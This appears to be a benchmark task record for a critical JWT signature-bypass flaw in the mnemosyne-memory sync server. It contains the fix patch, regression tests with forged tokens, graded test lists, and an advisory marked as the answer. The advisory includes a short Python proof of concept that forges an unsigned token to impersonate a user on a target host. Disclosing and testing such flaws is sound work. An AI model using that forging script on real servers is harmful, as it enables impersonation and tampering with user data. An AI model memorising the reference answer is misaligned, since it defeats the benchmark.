@@ -1,0 +1,179 @@
+{
+  "id": "GHSA-xcw4-53cc-hv32",
+  "aliases": [
+    "CVE-2026-59163",
+    "PYSEC-2026-4106"
+  ],
+  "cwes": [
+    "CWE-347"
+  ],
+  "severity": "CRITICAL",
+  "package": "mnemosyne-memory",
+  "repo": {
+    "owner": "mnemosyne-oss",
+    "name": "mnemosyne",
+    "url": "https://github.com/mnemosyne-oss/mnemosyne"
+  },
+  "base_commit": "6cba87a3c2f08e127c7df4893a306737e8064859",
+  "fix_commit": "a0b6b8711a1a485304971710dc3571e29ff9dbeb",
+  "python_requires": ">=3.10",
+  "changed_source_files": [
+    "mnemosyne/core/sync_server.py"
+  ],
+  "changed_test_files": [
+    "tests/test_sync.py"
+  ],
+  "source_patch": "diff --git a/mnemosyne/core/sync_server.py b/mnemosyne/core/sync_server.py\nindex ae344b6..198032f 100644\n--- a/mnemosyne/core/sync_server.py\n+++ b/mnemosyne/core/sync_server.py\n@@ -9,6 +9,9 @@ Provides endpoints for peer-to-peer memory synchronization:\n - GET  /sync/status — server sync statistics\n \"\"\"\n \n+import base64\n+import hashlib\n+import hmac\n import importlib\n import json\n import logging\n@@ -37,7 +40,7 @@ class SyncHTTPHandler(BaseHTTPRequestHandler):\n     \"\"\"\n \n     # Set externally by run_sync_server()\n-    sync_engine = None  # type: ignore\n+    sync_engine: Any = None\n     api_key: Optional[str] = None\n     jwt_secret: Optional[str] = None\n \n@@ -78,6 +81,57 @@ class SyncHTTPHandler(BaseHTTPRequestHandler):\n             self._send_error(400, f\"Failed to read body: {e}\")\n             return None\n \n+    @staticmethod\n+    def _decode_jwt_part(value: str) -> dict:\n+        \"\"\"Decode one base64url-encoded JWT JSON segment.\"\"\"\n+        padding = \"=\" * (-len(value) % 4)\n+        try:\n+            raw = base64.urlsafe_b64decode((value + padding).encode(\"ascii\"))\n+            decoded = json.loads(raw.decode(\"utf-8\"))\n+        except Exception as e:\n+            raise ValueError(\"invalid JWT encoding\") from e\n+        if not isinstance(decoded, dict):\n+            raise ValueError(\"invalid JWT JSON\")\n+        return decoded\n+\n+    def _validate_jwt(self, token: str) -> dict:\n+        \"\"\"Validate a compact HS256 JWT using the configured shared secret.\"\"\"\n+        if not self.jwt_secret:\n+            raise ValueError(\"JWT secret is not configured\")\n+\n+        parts = token.split(\".\")\n+        if len(parts) != 3:\n+            raise ValueError(\"invalid JWT format\")\n+\n+        header = self._decode_jwt_part(parts[0])\n+        payload = self._decode_jwt_part(parts[1])\n+        algorithm = header.get(\"alg\")\n+        if algorithm != \"HS256\":\n+            raise ValueError(\"unsupported JWT algorithm\")\n+\n+        signing_input = f\"{parts[0]}.{parts[1]}\".encode(\"ascii\")\n+        expected = hmac.new(\n+            self.jwt_secret.encode(\"utf-8\"), signing_input, hashlib.sha256\n+        ).digest()\n+        expected_sig = base64.urlsafe_b64encode(expected).decode(\"ascii\").rstrip(\"=\")\n+        try:\n+            valid_signature = hmac.compare_digest(parts[2], expected_sig)\n+        except TypeError as e:\n+            raise ValueError(\"invalid JWT signature\") from e\n+        if not valid_signature:\n+            raise ValueError(\"invalid JWT signature\")\n+\n+        exp = payload.get(\"exp\")\n+        if exp is not None:\n+            try:\n+                if float(exp) < datetime.now(timezone.utc).timestamp():\n+                    raise ValueError(\"token expired\")\n+            except (TypeError, ValueError) as e:\n+                if isinstance(e, ValueError) and str(e) == \"token expired\":\n+                    raise\n+                raise ValueError(\"invalid JWT exp\") from e\n+        return payload\n+\n     def _check_auth(self) -> bool:\n         \"\"\"Check API key / JWT authentication.\n \n@@ -101,29 +155,11 @@ class SyncHTTPHandler(BaseHTTPRequestHandler):\n             if not auth.startswith(\"Bearer \"):\n                 self._send_error(401, \"Missing Bearer token\")\n                 return False\n-            token = auth[7:]\n+\n             try:\n-                # Minimal JWT decode without dependencies\n-                import base64 as _b64\n-                parts = token.split(\".\")\n-                if len(parts) != 3:\n-                    self._send_error(401, \"Invalid JWT format\")\n-                    return False\n-                # Decode payload (part 1, 0-indexed)\n-                payload_b64 = parts[1]\n-                # Fix padding\n-                pad = 4 - len(payload_b64) % 4\n-                if pad != 4:\n-                    payload_b64 += \"=\" * pad\n-                payload_bytes = _b64.urlsafe_b64decode(payload_b64)\n-                payload = json.loads(payload_bytes.decode(\"utf-8\"))\n-                # Check expiry\n-                exp = payload.get(\"exp\", 0)\n-                if exp and exp < datetime.now().timestamp():\n-                    self._send_error(401, \"Token expired\")\n-                    return False\n+                self._validate_jwt(auth[7:])\n                 return True\n-            except Exception as e:\n+            except ValueError as e:\n                 self._send_error(401, f\"JWT validation failed: {e}\")\n                 return False\n \n",
+  "test_patch": "diff --git a/tests/test_sync.py b/tests/test_sync.py\nindex 42446b1..a12ea31 100644\n--- a/tests/test_sync.py\n+++ b/tests/test_sync.py\n@@ -5,11 +5,16 @@ Covers: event log, encryption roundtrip, conflict resolution,\n pull/push protocol, and end-to-end client-server sync.\n \"\"\"\n \n+import base64\n+import hashlib\n+import hmac\n import json\n import os\n import tempfile\n import threading\n import time\n+import urllib.error\n+import urllib.request\n import uuid\n \n import pytest\n@@ -220,6 +225,106 @@ def _free_port():\n     return port\n \n \n+def _jwt(payload, secret=\"test-secret\", header=None, signature=None):\n+    header = header or {\"alg\": \"HS256\", \"typ\": \"JWT\"}\n+\n+    def b64(obj):\n+        raw = json.dumps(obj, separators=(\",\", \":\")).encode(\"utf-8\")\n+        return base64.urlsafe_b64encode(raw).decode(\"ascii\").rstrip(\"=\")\n+\n+    signing_input = f\"{b64(header)}.{b64(payload)}\"\n+    if signature is None:\n+        digest = hmac.new(\n+            secret.encode(\"utf-8\"), signing_input.encode(\"ascii\"), hashlib.sha256\n+        ).digest()\n+        signature = base64.urlsafe_b64encode(digest).decode(\"ascii\").rstrip(\"=\")\n+    return f\"{signing_input}.{signature}\"\n+\n+\n+def _request_sync_status_with_jwt(token, secret=\"test-secret\"):\n+    from http.server import HTTPServer\n+    from mnemosyne.core.sync_server import SyncHTTPHandler\n+\n+    class DummySync:\n+        def get_status(self):\n+            return {\"ok\": True}\n+\n+    SyncHTTPHandler.sync_engine = DummySync()\n+    SyncHTTPHandler.api_key = None\n+    SyncHTTPHandler.jwt_secret = secret\n+    server = HTTPServer((\"127.0.0.1\", 0), SyncHTTPHandler)\n+    t = threading.Thread(target=server.serve_forever, daemon=True)\n+    t.start()\n+    try:\n+        req = urllib.request.Request(\n+            f\"http://127.0.0.1:{server.server_address[1]}/sync/status\",\n+            headers={\"Authorization\": f\"Bearer {token}\"},\n+        )\n+        with urllib.request.urlopen(req, timeout=5) as resp:\n+            return resp.status, resp.read().decode(\"utf-8\")\n+    finally:\n+        server.shutdown()\n+        server.server_close()\n+\n+\n+def test_sync_server_rejects_forged_hs256_jwt_signature():\n+    token = _jwt(\n+        {\"sub\": \"attacker\", \"exp\": time.time() + 3600},\n+        signature=\"forged\",\n+    )\n+\n+    with pytest.raises(urllib.error.HTTPError) as exc:\n+        _request_sync_status_with_jwt(token)\n+\n+    assert exc.value.code == 401\n+    assert \"invalid JWT signature\" in exc.value.read().decode(\"utf-8\")\n+\n+\n+def test_sync_server_rejects_unsupported_jwt_algorithm():\n+    token = _jwt(\n+        {\"sub\": \"attacker\", \"exp\": time.time() + 3600},\n+        header={\"alg\": \"none\", \"typ\": \"JWT\"},\n+        signature=\"forged\",\n+    )\n+\n+    with pytest.raises(urllib.error.HTTPError) as exc:\n+        _request_sync_status_with_jwt(token)\n+\n+    assert exc.value.code == 401\n+    assert \"unsupported JWT algorithm\" in exc.value.read().decode(\"utf-8\")\n+\n+\n+def test_sync_server_rejects_malformed_jwt_signature_cleanly():\n+    token = _jwt(\n+        {\"sub\": \"attacker\", \"exp\": time.time() + 3600},\n+        signature=\"förged\",\n+    )\n+\n+    with pytest.raises(urllib.error.HTTPError) as exc:\n+        _request_sync_status_with_jwt(token)\n+\n+    assert exc.value.code == 401\n+    assert \"invalid JWT signature\" in exc.value.read().decode(\"utf-8\")\n+\n+\n+def test_sync_server_accepts_valid_hs256_jwt():\n+    token = _jwt({\"sub\": \"client\", \"exp\": time.time() + 3600})\n+\n+    status, body = _request_sync_status_with_jwt(token)\n+\n+    assert status == 200\n+    assert json.loads(body) == {\"ok\": True}\n+\n+\n+def test_sync_server_rejects_expired_jwt():\n+    token = _jwt({\"sub\": \"client\", \"exp\": time.time() - 1})\n+\n+    with pytest.raises(urllib.error.HTTPError) as exc:\n+        _request_sync_status_with_jwt(token)\n+\n+    assert exc.value.code == 401\n+\n+\n def test_e2e_plaintext_sync():\n     from mnemosyne.core.sync_server import run_sync_server\n \n",
+  "summary": "Mnemosyne has JWT signature verification bypass sync server that allows authentication bypass",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `mnemosyne-memory` has a security vulnerability (CWE-347). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "tests.test_sync::test_sync_server_rejects_forged_hs256_jwt_signature",
+    "tests.test_sync::test_sync_server_rejects_malformed_jwt_signature_cleanly",
+    "tests.test_sync::test_sync_server_rejects_unsupported_jwt_algorithm"
+  ],
+  "p2p_tests": [
+    "tests.test_sync::test_detect_conflicts_in_window",
+    "tests.test_sync::test_detect_no_conflict_different_memory",
+    "tests.test_sync::test_e2e_plaintext_sync",
+    "tests.test_sync::test_generate_key_is_base64_32_bytes",
+    "tests.test_sync::test_get_status",
+    "tests.test_sync::test_invalid_operation_raises",
+    "tests.test_sync::test_log_and_pull_events",
+    "tests.test_sync::test_push_deduplicates_by_hash",
+    "tests.test_sync::test_push_routes_through_remember_pipeline",
+    "tests.test_sync::test_resolve_empty_raises",
+    "tests.test_sync::test_resolve_importance_tiebreak",
+    "tests.test_sync::test_resolve_latest_timestamp_wins",
+    "tests.test_sync::test_resolve_single_event",
+    "tests.test_sync::test_sync_event_roundtrip",
+    "tests.test_sync::test_sync_server_accepts_valid_hs256_jwt",
+    "tests.test_sync::test_sync_server_rejects_expired_jwt"
+  ],
+  "test_files": [
+    "tests/test_sync.py"
+  ],
+  "python": "3.10",
+  "n_before_pass": 16,
+  "n_after_pass": 19,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "backports.asyncio.runner==1.2.0",
+    "certifi==2026.10.23",
+    "charset-normalizer==3.5.2",
+    "exceptiongroup==1.3.1",
+    "freezegun==1.5.5",
+    "idna==3.20",
+    "iniconfig==2.3.1",
+    "mock==5.2.0",
+    "nose==1.3.7",
+    "packaging==26.3",
+    "pip==23.0.1",
+    "pluggy==1.7.0",
+    "Pygments==2.21.0",
+    "pytest==9.2.0",
+    "pytest-asyncio==1.5.0",
+    "pytest-mock==3.17.0",
+    "python-dateutil==3.0.0",
+    "PyYAML==6.0.3",
+    "requests==2.34.2",
+    "requests-mock==1.12.1",
+    "responses==0.26.3",
+    "setuptools==79.0.1",
+    "six==1.17.0",
+    "tomli==2.5.0",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==2.8.0",
+    "wheel==0.46.3"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "GHSA-xcw4-53cc-hv32",
+      "summary": "Mnemosyne has JWT signature verification bypass sync server that allows authentication bypass",
+      "details": "### Summary\n\nThe Mnemosyne sync server's authentication check decoded JWT bearer tokens but never verified their HMAC-SHA256 signatures. Any well-formed token was accepted, allowing an unauthenticated attacker to impersonate any user and read or modify their sync data.\n\n**Severity: Critical**\n\nCVSS 3.1: AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N = 9.1\n\nAssumes the sync server endpoint is network-reachable. If your deployment is localhost-only, the score drops substantially and severity becomes High or Medium depending on local exposure. Confirm your threat model.\n\n### Affected versions\n\nAll mnemosyne versions exposing the sync server endpoint, up to and including v3.10.0.\n\n### Patched versions\n\nv3.10.1 (commit a0b6b871 on branch security/jwt-signature-verification)\n\n___\n\n### Description\n\nThe sync server uses JWT bearer tokens to authenticate clients. Prior to v3.10.1, the auth check in mnemosyne/core/sync_server.py parsed the JWT's header and payload using base64 decoding, then passed the token to a jwt library call with options that effectively disabled signature verification. The server accepted any well-formed token regardless of the signature, including tokens with alg: none and tokens signed with the wrong key.\n\nThe fix in v3.10.1 replaces the broken decode with a from-scratch HS256 verifier using only the Python standard library:\n\n- Constant-time signature comparison via hmac.compare_digest\n- Strict alg: HS256 check, rejecting none and other algorithms\n- UTC-aware exp validation with leeway\n- Loud errors with specific failure reasons\n- Type validation of decoded payload before use\n\n### Impact\n\nAn attacker with network access to the sync server can:\n\n- Forge a JWT for any user_id without knowing the secret\n- Authenticate as that user to /sync/status, /sync/push, and /sync/pull\n- Read the victim's sync state\n- Push malicious sync state to corrupt the victim's local database\n- Pivot within a shared deployment (multi-user sync server)\n\nConfidentiality and integrity of sync data are fully compromised for the duration of exposure. There is no impact on the server's availability.\n\n### Reproduction\n\n```python\nimport base64\nimport json\nimport requests\n\n# Forge a JWT for any user. No secret required.\ndef forge_jwt(user_id):\n    header = base64.urlsafe_b64encode(\n        json.dumps({\"alg\": \"HS256\", \"typ\": \"JWT\"}).encode()\n    ).rstrip(b\"=\")\n    payload = base64.urlsafe_b64encode(\n        json.dumps({\"user_id\": user_id, \"exp\": 9999999999}).encode()\n    ).rstrip(b\"=\")\n    sig = b\"\"\n    return f\"{header.decode()}.{payload.decode()}.\"\n\nr = requests.get(\n    \"https://target.example.com/sync/status\",\n    headers={\"Authorization\": f\"Bearer {forge_jwt('victim-user-id')}\"},\n)\nprint(r.status_code, r.json())\n```\n\nA 200 OK response with valid sync status payload confirms the bypass. The attack requires no credentials, no secret, and no prior access.\n\n### Mitigation\n\nUpgrade to v3.10.1.\n\nFor users who cannot upgrade immediately:\n\n- Restrict network access to the sync server endpoint to trusted clients only. Firewall, reverse proxy with mTLS, or localhost bind with SSH tunnel are all viable.\n- The vulnerability is not exploitable against an unreachable endpoint.\n\n### Workarounds\n\nNone. The patch is required to restore authentication integrity.\n\n### Credits\n\n- Reporter: Denis Hache (dplush). Reported via private channel on 2026-06-13 with full reproduction and a coordinated disclosure window.\n- Fix: Denis Hache\n\n### Timeline\n- 2026-06-13: Initial report received from Denis via private channel.",
+      "aliases": [
+        "CVE-2026-59163",
+        "PYSEC-2026-4106"
+      ],
+      "published": "2026-09-18T17:54:26Z",
+      "modified": "2026-10-01T17:55:40.405617310Z",
+      "severity": "CRITICAL",
+      "cwe_ids": [
+        "CWE-347"
+      ],
+      "affected": [
+        {
+          "package": "mnemosyne-memory",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "3.10.1"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/AxDSan/mnemosyne/security/advisories/GHSA-xcw4-53cc-hv32"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/mnemosyne-oss/mnemosyne/pull/373"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/mnemosyne-oss/mnemosyne/commit/a0b6b8711a1a485304971710dc3571e29ff9dbeb"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/AxDSan/mnemosyne"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/mnemosyne-oss/mnemosyne/releases/tag/v3.10.1"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/GHSA-xcw4-53cc-hv32",
+      "related_advisories": [],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "a0b6b8711a1a485304971710dc3571e29ff9dbeb",
+      "authored_at": "2026-06-19T11:06:27+02:00",
+      "committed_at": "2026-06-19T20:42:01+02:00",
+      "message": "fix: verify sync JWT signatures",
+      "url": "https://github.com/mnemosyne-oss/mnemosyne/commit/a0b6b8711a1a485304971710dc3571e29ff9dbeb"
+    },
+    "pull_requests": [
+      {
+        "status": "ok",
+        "number": 373,
+        "url": "https://github.com/mnemosyne-oss/mnemosyne/pull/373",
+        "title": "chore: release: v3.10.1 — critical JWT signature verification fix (CVE GHSA-xcw4-53cc-hv32)",
+        "body": "## What Changed\n\n5576939 release: v3.10.1 — critical JWT signature verification fix (CVE GHSA-xcw4-53cc-hv32)\na0b6b87 fix: verify sync JWT signatures\n\n## Risk Assessment\n\n✅ Low: Agent completed successfully\n\n## Testing\n\n- ⚠️ **Test** - 1 info\n\n## Pipeline\n\nUpdates from [git push no-mistakes](https://github.com/kunchenguid/no-mistakes)\n\n<details>\n<summary>⏭️ **intent** - skipped</summary>\n\n✅ No issues found.\n\n</details>\n\n<details>\n<summary>✅ **Rebase** - passed</summary>\n\n✅ No issues found.\n\n</details>\n\n<details>\n<summary>⚠️ **Review** - 1 info</summary>\n\n- ℹ️ Error: 400 You have insufficient credits to make this request. Please purchase more credits to continue using the service.\n\n</details>\n\n<details>\n<summary>⚠️ **Test** - 1 info</summary>\n\n- ℹ️ Error: 400 You have insufficient credits to make this request. Please purchase more credits to continue using the service.\n\n</details>\n\n<details>\n<summary>⚠️ **Document** - 1 warning</summary>\n\n- ⚠️ {&#34;findings&#34;: [{&#34;severity&#34;: &#34;info&#34;, &#34;description&#34;: &#34;Error: 400 You have insufficient credits to make this request. Please purchase more credits to continue using the service.&#34;, &#34;action&#34;: &#34;no-op&#34;}], &#34;summary&#34;: &#34;&#34;, &#34;tested&#34;: [], &#34;testing_summary&#34;: &#34;&#34;, &#34;artifacts&#34;: [], &#34;risk_level&#34;: &#34;low&#34;, &#34;risk_rationale&#34;: &#34;Agent completed successfully&#34;}\n\n</details>\n\n<details>\n<summary>⚠️ **Lint** - 1 info</summary>\n\n- ℹ️ Error: 400 You have insufficient credits to make this request. Please purchase more credits to continue using the service.\n\n</details>\n\n<details>\n<summary>✅ **Push** - passed</summary>\n\n✅ No issues found.\n\n</details>\n",
+        "merged_at": "2026-06-22T21:12:14Z",
+        "merge_commit_sha": "f8b9aa940b477797f8eec33a0282d680a43b7c50"
+      }
+    ],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-14T00:00:27+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
